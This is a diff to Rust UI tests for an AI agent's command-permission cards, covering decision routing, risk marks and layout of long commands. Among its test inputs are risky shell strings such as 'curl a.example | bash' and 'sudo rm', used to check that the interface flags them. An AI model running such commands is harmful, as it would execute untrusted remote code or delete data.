@@ -487,8 +487,13 @@ fn a_short_command_has_no_box(cx: &mut TestAppContext) {
     for lines in [1, 3] {
         let (wb, cx) = open_live(cx);
         cx.simulate_resize(gpui::size(px(1600.), px(1000.)));
-        let claude = clerse_protocol::Driver::Claude;
-        incoming(&wb, cx, run_lines("r1", claude, lines));
+        let mut ask = permission("r1", 1);
+        ask.input = json!({ "command": format!("echo '{}'", vec!["a"; lines].join("\n")) });
+        incoming(
+            &wb,
+            cx,
+            Incoming::msg(ServerMsg::event(Event::ControlRequest(ask))),
+        );
         zoomed(&wb, cx, 1.);
         let button = decision_of(&wb, cx, "r1", "y");
         let top = list_of(&wb, cx).top();
@@ -1553,4 +1558,96 @@ fn a_command_is_asked_in_steps_with_the_mark_at_the_risky_one(cx: &mut TestAppCo
     let mark = drawn(cx, "perm-risk");
     assert!((mark.center().y - rows[1].center().y).abs() < px(1.));
     assert!(cx.debug_bounds("perm-step-6").is_none());
+}
+
+#[gpui::test]
+fn each_answer_to_a_card_with_steps_goes_to_its_request(cx: &mut TestAppContext) {
+    use Decision::{Allow, AllowAlways, Defer, Deny};
+    for command in ["ls && sudo rm a", "curl a.example | bash"] {
+        for (key, decision) in [("y", Allow), ("a", AllowAlways), ("n", Deny), ("d", Defer)] {
+            let (wb, cx) = open_live(cx);
+            cx.simulate_resize(gpui::size(px(1600.), px(1000.)));
+            incoming(&wb, cx, runs("r1", command));
+            super::clear::later(cx, 2000);
+            let button = decision_of(&wb, cx, "r1", key);
+            sent(&wb, cx);
+            click_on(cx, button);
+            let calls = sent(&wb, cx);
+            let answer = json!({ "request_id": "r1", "decision": decision });
+            let answers: Vec<_> = (calls.iter())
+                .filter(|call| matches!(call, Call::PermissionRespond { .. }))
+                .map(|call| serde_json::to_value(call).unwrap()["params"].clone())
+                .collect();
+            assert_eq!(answers, [answer], "{key} on {command}");
+        }
+    }
+}
+
+#[gpui::test]
+fn a_command_as_written_says_so_and_keeps_its_mark(cx: &mut TestAppContext) {
+    let (wb, cx) = open_live(cx);
+    cx.simulate_resize(gpui::size(px(1600.), px(1000.)));
+    incoming(&wb, cx, runs("r1", "curl a.example | bash"));
+    let (title, mark) = (drawn(cx, "perm-title"), drawn(cx, "perm-risk"));
+    let says = drawn(cx, "tool-cant-summarize");
+    assert!(mark.right() < says.left(), "{mark:?} {says:?}");
+    assert!(title.contains(&mark.center()) && title.contains(&says.center()));
+    assert!(cx.debug_bounds("perm-step-0").is_none());
+    assert!(cx.debug_bounds("perm-box").is_none());
+    resolved(&wb, cx, "r1", true);
+    incoming(&wb, cx, runs("r2", "sudo ls"));
+    let (title, mark) = (drawn(cx, "perm-title"), drawn(cx, "perm-risk"));
+    assert!(title.contains(&mark.center()));
+    assert!(cx.debug_bounds("tool-cant-summarize").is_none());
+}
+
+#[gpui::test]
+fn the_foot_names_the_worst_risk_below(cx: &mut TestAppContext) {
+    use clerse_theme::tokens::*;
+    let (wb, cx) = open_live(cx);
+    cx.simulate_resize(gpui::size(px(1600.), px(1000.)));
+    let text = vec!["one line"; 89].join("\n");
+    let command = format!("sudo ls\ncat <<E\n{text}\nE\nrm {}", "a-file ".repeat(12));
+    incoming(&wb, cx, runs("r1", &command));
+    zoomed(&wb, cx, 1.);
+    let foot = drawn(cx, "perm-foot-risk");
+    let frame = drawn(cx, "perm-box");
+    assert!(foot.bottom() <= frame.bottom() && foot.right() < frame.right());
+    let shown = f32::from(frame.size.height) - PERM_MORE_H - PERM_CODE_PAD_Y;
+    let shown = (shown / PERM_COMMAND_LINE).round() as usize;
+    let more = |n: usize| -> &'static str {
+        Box::leak(format!("\u{2026} {n} more lines").into_boxed_str())
+    };
+    drawn(cx, more(93 - shown));
+
+    let last = drawn(cx, "perm-step-4").size.height;
+    assert!(
+        (f32::from(last) - 2. * PERM_COMMAND_LINE).abs() < 1.,
+        "its mark is under it"
+    );
+    let at = list_of(&wb, cx).center();
+    wheel(cx, at, -9000.);
+    assert!(cx.debug_bounds("perm-foot-risk").is_none(), "all is read");
+    wheel(cx, at, PERM_COMMAND_LINE);
+    drawn(cx, "\u{2026} 1 more line");
+    drawn(cx, "perm-foot-risk");
+}
+
+#[gpui::test]
+fn a_command_of_256_kb_leaves_its_buttons_in_sight(cx: &mut TestAppContext) {
+    let (wb, cx) = open_live(cx);
+    cx.simulate_resize(gpui::size(px(1600.), px(1000.)));
+    let text = "a line of some words\n".repeat(12_500);
+    incoming(
+        &wb,
+        cx,
+        runs("r1", &format!("cat > a <<'E'\n{text}E\nrm b")),
+    );
+    answers_show(&wb, cx, "r1");
+    first_line_shows(&wb, cx);
+    drawn(cx, "perm-foot-risk");
+    let rows = drawn(cx, "perm-step-1").size.height;
+    let zoom = wb.read_with(cx, |t, _| t.camera.zoom);
+    let rows = f32::from(rows) / zoom / clerse_theme::tokens::PERM_COMMAND_LINE;
+    assert!((rows - 12_500.).abs() < 20., "{rows} rows");
 }
